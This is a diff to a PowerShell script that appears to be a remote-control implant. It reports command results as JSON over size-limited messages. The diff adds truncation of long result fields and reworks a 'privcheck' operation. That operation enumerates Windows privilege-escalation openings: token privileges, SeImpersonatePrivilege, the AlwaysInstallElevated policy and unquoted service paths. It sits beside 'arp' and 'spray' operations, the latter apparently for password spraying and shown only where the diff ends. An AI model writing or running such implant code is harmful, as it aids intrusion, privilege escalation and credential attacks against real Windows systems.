@@ -231,6 +231,15 @@ try {
                     if ("$Prefix $json".Length -le $MaxMsgLen) { break }
                 }
             }
+            if ($Payload.ContainsKey('data') -and $Payload['data'] -is [hashtable]) {
+                $dd = $Payload['data']
+                foreach ($k in @($dd.Keys)) {
+                    $v = $dd[$k]
+                    if ($v -is [string] -and $v.Length -gt 240) { $dd[$k] = $v.Substring(0, 240) + '...(truncated)'; $dd['truncated'] = $true }
+                    elseif ($v -is [System.Collections.IList] -and $v.Count -gt 8) { $dd[$k] = @($v | Select-Object -First 8); $dd['truncated'] = $true }
+                }
+                $Payload['data'] = $dd
+            }
             $json = $Payload | ConvertTo-Json -Depth 6 -Compress
             $content = "$Prefix $json"
             if ($content.Length -gt $MaxMsgLen) {
@@ -687,14 +696,15 @@ Start-Process -FilePath `$bin$argPart
                 return @{ op = 'arp'; output = ((arp -a) -join "`n") }
             }
             'privcheck' {
-                $who = @((whoami /priv 2>$null) -join "`n")
-                $grp = @((whoami /groups 2>$null) -join "`n")
+                $whoTxt = ((whoami /priv 2>$null) -join "`n")
+                $privNames = @((whoami /priv 2>$null) -split "`n" | ForEach-Object { $t = ($_ -split '\s{2,}')[0].Trim(); if ($t -match 'Privilege$') { $t } })
+                $grpCount = @((whoami /groups 2>$null) | Select-String -SimpleMatch 'Group name').Count
                 $ai = $null
                 try { $ai = (Get-ItemProperty 'HKLM:\SOFTWARE\Policies\Microsoft\Windows\Installer' -ErrorAction SilentlyContinue).AlwaysInstallElevated } catch { }
                 $unq = @()
-                try { $unq = @(Get-CimInstance Win32_Service | Where-Object { $_.PathName -and $_.PathName -notmatch '^"' -and $_.PathName -match ' ' } | ForEach-Object { @{ name = $_.Name; path = $_.PathName; state = $_.State; start = $_.StartMode } }) } catch { }
-                $seimp = ($who -join "`n") -match 'SeImpersonatePrivilege' -and ($who -join "`n") -match 'SeImpersonatePrivilege[^\n]*Enabled'
-                return @{ op = 'privcheck'; whoami_priv = $who; groups = $grp; always_install_elevated = $ai; unquoted_services = $unq; has_seimpersonate = [bool]$seimp }
+                try { $unq = @(Get-CimInstance Win32_Service | Where-Object { $_.PathName -and $_.PathName -notmatch '^"' -and $_.PathName -match ' ' } | ForEach-Object { @{ name = $_.Name; path = $_.PathName } }) } catch { }
+                $seimp = $whoTxt -match 'SeImpersonatePrivilege' -and ($whoTxt -match 'SeImpersonatePrivilege[^\n]*Enabled')
+                return @{ op = 'privcheck'; user = (whoami); privs = ($privNames -join ' '); groups_count = $grpCount; always_install_elevated = $ai; has_seimpersonate = [bool]$seimp; unquoted_count = $unq.Count; unquoted_top = @($unq | Select-Object -First 3) }
             }
             'spray' {
                 $h = [string]$Params.host
